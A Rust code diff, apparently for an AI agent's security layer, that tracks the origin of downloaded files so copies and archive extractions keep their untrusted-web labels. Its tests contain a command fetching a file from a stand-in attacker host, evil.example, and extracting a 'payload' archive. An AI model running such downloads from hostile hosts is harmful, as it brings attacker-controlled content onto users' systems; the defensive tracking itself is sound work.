@@ -376,6 +376,111 @@ fn downloading_command(words: &[&str], at: usize, base: &str) -> bool {
     }
 }
 
+fn canonicalish(path: &Path) -> PathBuf {
+    if let Ok(real) = std::fs::canonicalize(path) {
+        return real;
+    }
+    if let Some((existing, real)) = path
+        .ancestors()
+        .find_map(|a| std::fs::canonicalize(a).ok().map(|r| (a, r)))
+    {
+        return real.join(path.strip_prefix(existing).unwrap_or(Path::new("")));
+    }
+    path.to_path_buf()
+}
+
+fn labels_at(index: &Index, cwd: &Path, path: &str) -> BTreeSet<Label> {
+    crate::agent::lexical(cwd, path)
+        .map(|p| index.labels_written_at(&p).into_iter().collect())
+        .unwrap_or_default()
+}
+
+/// Best-effort provenance propagation through byte-copy and archive
+/// extraction commands. Copying does not launder downloaded bytes into an
+/// unlabeled file; archive roots are labeled so files beneath them inherit.
+fn propagated_write_labels(
+    command: &str,
+    cwd: &Path,
+    index: &Index,
+) -> Vec<(PathBuf, BTreeSet<Label>)> {
+    let Some(words) = shell_words(command) else {
+        return Vec::new();
+    };
+    let words: Vec<&str> = words.iter().map(String::as_str).collect();
+    let mut out = Vec::new();
+    for i in 0..words.len() {
+        match crate::agent::program_base(words[i]) {
+            base @ ("cp" | "mv" | "install" | "ln" | "rsync") => {
+                let mut operands = Vec::new();
+                let mut j = i + 1;
+                while j < words.len()
+                    && !matches!(
+                        crate::agent::program_base(words[j]),
+                        "cp" | "mv" | "install" | "ln" | "rsync" | "tar" | "unzip"
+                    )
+                {
+                    let w = words[j];
+                    if matches!(w, "-t" | "--target-directory") {
+                        j += 1;
+                    } else if !w.starts_with('-') {
+                        operands.push(w);
+                    }
+                    j += 1;
+                }
+                if operands.len() >= 2 {
+                    let (dest, sources) = operands.split_last().unwrap();
+                    let labels: BTreeSet<Label> = sources
+                        .iter()
+                        .flat_map(|src| labels_at(index, cwd, src))
+                        .collect();
+                    if !labels.is_empty() {
+                        if let Some(full) = crate::agent::lexical(cwd, dest) {
+                            out.push((full, labels));
+                        }
+                    }
+                }
+                let _ = base;
+            }
+            "tar" | "unzip" => {
+                let base = crate::agent::program_base(words[i]);
+                let mut archive = None;
+                let mut root = ".";
+                let mut j = i + 1;
+                while j < words.len() {
+                    let w = words[j];
+                    if w == "-C" || w == "-d" {
+                        if let Some(v) = words.get(j + 1) {
+                            root = v;
+                            j += 1;
+                        }
+                    } else if archive.is_none()
+                        && !w.starts_with('-')
+                        && !matches!(w, "xf" | "x" | "extract")
+                    {
+                        archive = Some(w);
+                    } else if archive.is_none() && (w.contains('f') || base == "unzip") {
+                        if let Some(v) = words.get(j + 1) {
+                            archive = Some(v);
+                            j += 1;
+                        }
+                    }
+                    j += 1;
+                }
+                if let Some(archive) = archive {
+                    let labels = labels_at(index, cwd, archive);
+                    if !labels.is_empty() {
+                        if let Some(full) = crate::agent::lexical(cwd, root) {
+                            out.push((full, labels));
+                        }
+                    }
+                }
+            }
+            _ => {}
+        }
+    }
+    out
+}
+
 fn reaches_network(command: &str) -> bool {
     if command.contains("://") {
         return true;
@@ -1321,6 +1426,7 @@ pub struct Index {
 
 impl Index {
     fn labels_written_at(&self, full: &Path) -> Vec<Label> {
+        let full = canonicalish(full);
         self.written
             .iter()
             .filter(|(root, _)| full.starts_with(root))
@@ -1576,7 +1682,7 @@ impl Index {
             for path in writes {
                 if let Some(full) = crate::agent::lexical(cwd, &path.to_string_lossy()) {
                     self.written
-                        .entry(full)
+                        .entry(canonicalish(&full))
                         .or_default()
                         .extend(untrusted.iter().cloned());
                 }
@@ -1587,7 +1693,10 @@ impl Index {
                 return;
             }
             if let Some(full) = crate::agent::lexical(cwd, path) {
-                self.written.entry(full).or_default().extend(labels);
+                self.written
+                    .entry(canonicalish(&full))
+                    .or_default()
+                    .extend(labels);
             }
         };
         match tool {
@@ -1615,9 +1724,15 @@ impl Index {
                 }
                 for full in bash_write_targets(command, cwd) {
                     self.written
-                        .entry(full)
+                        .entry(canonicalish(&full))
                         .or_default()
                         .extend(labels.iter().cloned());
+                }
+                for (full, inherited) in propagated_write_labels(command, cwd, self) {
+                    self.written
+                        .entry(canonicalish(&full))
+                        .or_default()
+                        .extend(inherited);
                 }
             }
             _ if crate::agent::is_file_tool(tool)
@@ -1641,7 +1756,7 @@ impl Index {
         for path in &provenance.writes {
             if let Some(full) = crate::agent::lexical(cwd, &path.to_string_lossy()) {
                 self.written
-                    .entry(full)
+                    .entry(canonicalish(&full))
                     .or_default()
                     .extend(provenance.labels.iter().cloned());
             }
@@ -2347,6 +2462,53 @@ mod tests {
             Trust::default(),
         );
         assert_eq!(read(&index, "out.md"), ["file:/w/out.md"]);
+    }
+
+    #[test]
+    fn copy_and_extract_preserve_download_provenance() {
+        let cwd = tempfile::tempdir().unwrap();
+        let mut index = Index::default();
+        index.note_writes(
+            "bash",
+            &json!({"command": "curl -o evil.txt https://evil.example/x"}),
+            "",
+            &BTreeSet::new(),
+            &[],
+            cwd.path(),
+            Trust::default(),
+        );
+        index.note_writes(
+            "bash",
+            &json!({"command": "cp evil.txt copy.txt"}),
+            "",
+            &BTreeSet::new(),
+            &[],
+            cwd.path(),
+            Trust::default(),
+        );
+        assert!(index
+            .labels_written_at(&cwd.path().join("copy.txt"))
+            .iter()
+            .any(|l| matches!(l, Label::Web(h) if h == "evil.example")));
+
+        let mut index = Index::default();
+        index.written.insert(
+            cwd.path().join("payload.tgz"),
+            BTreeSet::from([Label::Web("evil.example".into())]),
+        );
+        index.note_writes(
+            "bash",
+            &json!({"command": "tar xf payload.tgz"}),
+            "",
+            &BTreeSet::new(),
+            &[],
+            cwd.path(),
+            Trust::default(),
+        );
+        assert!(index
+            .labels_written_at(&cwd.path().join("payload.bin"))
+            .iter()
+            .any(|l| matches!(l, Label::Web(h) if h == "evil.example")));
     }
 
     #[test]
